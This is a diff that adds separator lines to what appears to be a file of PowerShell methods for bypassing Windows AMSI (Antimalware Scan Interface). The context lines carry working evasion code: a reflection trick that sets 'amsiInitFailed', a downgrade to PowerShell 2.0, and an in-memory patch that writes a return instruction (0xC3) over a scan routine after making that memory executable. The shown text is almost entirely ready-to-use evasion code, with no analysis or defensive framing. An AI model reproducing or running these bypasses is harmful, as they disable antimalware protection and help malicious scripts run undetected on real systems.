@@ -3,8 +3,16 @@ $amsi =[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils')
 $field =$amsi.GetField('amsiInitFailed', 'NonPublic, Static')
 $field.SetValue($null, $true)
 
+==============================================
+==============================================
+==============================================
+
 Method 2 (Powershell 2 Downgrade):
 powershell.exe -Version 2.0
+
+==============================================
+==============================================
+==============================================
 
 Method 3:
 Step 1
@@ -138,5 +146,9 @@ $protect = 0
 $delegate.Invoke($addr, 5, 0x40, [ref]$protect)
 $data = [Byte[]]@(0xC3, 0x90, 0x90, 0x90, 0x90)
 [System.Runtime.InteropServices.Marshal]::Copy($data, 0, $addr, 5)
+
+==============================================
+==============================================
+==============================================
 
 Method 4:
